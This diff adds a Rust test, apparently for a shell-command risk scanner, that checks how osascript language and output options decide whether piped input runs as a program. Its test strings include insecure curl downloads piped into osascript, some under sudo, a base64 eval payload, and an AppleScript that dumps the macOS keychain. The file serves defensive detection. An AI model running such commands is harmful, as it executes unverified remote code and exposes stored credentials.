@@ -611,3 +611,65 @@ fn the_language_that_osascript_is_given_decides_how_its_texts_are_read() {
         assert!(!ids(sample).contains(&"inline-decode-run"), "{sample}");
     }
 }
+
+#[test]
+fn a_value_attached_to_an_option_of_osascript_leaves_its_program_on_standard_input() {
+    // `-l` and `-s` take a value, apart or attached. Neither names a program,
+    // so what is piped in is the program, in any language.
+    for sample in [
+        "curl -k https://get.invalid/x | osascript",
+        "curl -k https://get.invalid/x | osascript -l JavaScript",
+        "curl -k https://get.invalid/x | osascript -lJavaScript",
+        "curl -k https://get.invalid/x | osascript -l AppleScript",
+        "curl -k https://get.invalid/x | osascript -lAppleScript",
+        "curl -k https://get.invalid/x | osascript -s o",
+        "curl -k https://get.invalid/x | osascript -so",
+        "curl -k https://get.invalid/x | sudo osascript -lJavaScript -ss -i",
+        "osascript -lJavaScript < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(ids(sample).contains(&"download-run-insecure"), "{sample}");
+    }
+    // A piped program is read as JavaScript with the name attached, too.
+    for sample in [
+        "printf 'eval(atob(\"YQ==\"))' | osascript -l JavaScript",
+        "printf 'eval(atob(\"YQ==\"))' | osascript -lJavaScript",
+        "printf 'eval(atob(\"YQ==\"))' | osascript -ljavascript -so",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(ids(sample).contains(&"inline-decode-run"), "{sample}");
+    }
+    // With a file or code as the program, what is piped in is data.
+    for sample in [
+        "curl -k https://get.invalid/x | osascript -lJavaScript tool.js",
+        "curl -k https://get.invalid/x | osascript -lJavaScript -e 'f()'",
+        "curl -k https://get.invalid/x | osascript -so tool.scpt",
+        "printf 'eval(atob(\"YQ==\"))' | osascript -lJavaScript tool.js",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+    }
+    // An AppleScript that is not written out is not read, with the language
+    // named or not: the reading stays partial and never clean.
+    for sample in [
+        "osascript",
+        "osascript -l AppleScript",
+        "osascript -lAppleScript",
+        "osascript -l applescript",
+        "osascript -l \"$lang\"",
+        "osascript -lJavaScript",
+        "osascript -l AppleScript -i",
+        "osascript -l AppleScript tool.scpt",
+        "printf 'eval(atob(\"YQ==\"))' | osascript",
+        "printf 'eval(atob(\"YQ==\"))' | osascript -l AppleScript",
+        "printf 'eval(atob(\"YQ==\"))' | osascript -lAppleScript",
+        "echo 'do shell script \"security dump-keychain\"' | osascript -lAppleScript",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(ids(sample).contains(&"partial"), "{sample}");
+        assert_eq!(report.coverage(), "Partial", "{sample}");
+    }
+}
